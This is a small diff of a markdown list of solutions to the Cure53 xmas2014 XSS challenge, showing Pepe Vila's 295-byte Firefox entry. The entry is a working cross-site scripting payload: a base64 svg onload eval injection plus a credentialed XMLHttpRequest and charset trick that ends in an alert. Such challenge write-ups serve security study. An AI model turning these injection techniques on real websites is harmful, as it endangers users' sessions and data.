@@ -218,7 +218,8 @@ URL: http://tinyurl.com/kzlqr33
 ### Pepe Vila, 295 bytes, FF35, requires a click
 
 ```javascript
-https://cure53.de/xmas2014/?it=PHN2Zy9vbmxvYWQ9ZXZhbCh1bmVzY2FwZShVUkwpKT4=#
+https://cure53.de/xmas2014/?it=
+PHN2Zy9vbmxvYWQ9ZXZhbCh1bmVzY2FwZShVUkwpKT4=#
 with(new XMLHttpRequest)open('POST',_=links[14]+'?charset=iso-2022-jp'),withCredentials=onerror=e=>location=_,
 send(d=new FormData,d.append('file',
 new Blob,"$B.onfocus=target=href=`javascript:alert('${offsetParent['innerHTML']['split']`'`[9]}')`"))
